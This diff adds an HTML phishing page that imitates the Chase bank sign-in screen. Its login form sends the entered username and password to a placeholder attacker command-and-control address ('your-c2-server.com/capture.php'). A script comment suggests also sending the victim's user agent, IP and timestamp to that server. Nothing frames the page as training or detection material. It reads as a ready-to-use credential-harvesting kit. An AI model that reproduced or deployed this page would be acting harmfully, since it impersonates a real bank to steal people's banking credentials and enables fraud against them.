@@ -1,0 +1,43 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Chase Online - Sign in</title>
+    <style>
+        body { font-family: Arial; background: #f1f1f1; margin:0; padding:40px; }
+        .container { max-width: 420px; margin: auto; background: white; border: 1px solid #ccc; padding: 30px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); }
+        input { width: 100%; padding: 12px; margin: 8px 0; border: 1px solid #999; box-sizing: border-box; }
+        button { width: 100%; padding: 14px; background: #007ac0; color: white; border: none; font-size: 16px; cursor: pointer; }
+        .logo { text-align: center; font-size: 28px; color: #007ac0; font-weight: bold; margin-bottom: 20px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">CHASE</div>
+        <h2>Sign in to Chase Online</h2>
+        <form action="http://your-c2-server.com/capture.php" method="POST">
+            <label>Username / Email</label>
+            <input type="text" name="username" required autocomplete="off">
+            
+            <label>Password</label>
+            <input type="password" name="password" required autocomplete="off">
+            
+            <button type="submit">Sign In</button>
+        </form>
+        <p style="text-align:center; font-size:12px; margin-top:20px;">
+            Secure login powered by Chase Bank © 2025
+        </p>
+    </div>
+    
+    <script>
+        // Optional: capture additional data (IP, user-agent, etc.)
+        document.querySelector('form').addEventListener('submit', function() {
+            let extra = {
+                ip: 'client_ip',
+                ua: navigator.userAgent,
+                timestamp: new Date().toISOString()
+            };
+            // You can POST this extra data via fetch to your C2 before or after form submit
+        });
+    </script>
+</body>
+</html>
